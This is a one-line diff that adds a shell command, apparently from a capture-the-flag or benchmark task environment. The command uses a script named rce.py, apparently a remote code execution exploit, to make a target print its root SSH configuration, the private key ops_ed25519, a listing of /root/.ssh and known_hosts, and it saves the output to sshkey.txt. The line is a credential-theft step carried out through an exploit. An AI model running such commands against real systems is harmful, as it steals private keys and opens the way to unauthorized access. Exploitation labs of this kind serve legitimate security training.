@@ -1,0 +1,1 @@
+cd /app/data/tasks/1/i16 && python3 rce.py 'echo "=== ssh config ==="; cat /root/.ssh/config; echo "=== ops_ed25519 ==="; cat /root/.ssh/ops_ed25519; echo "=== authorized_keys? ==="; ls -la /root/.ssh/; echo "=== known_hosts ==="; cat /root/.ssh/known_hosts 2>&1' | tee sshkey.txt
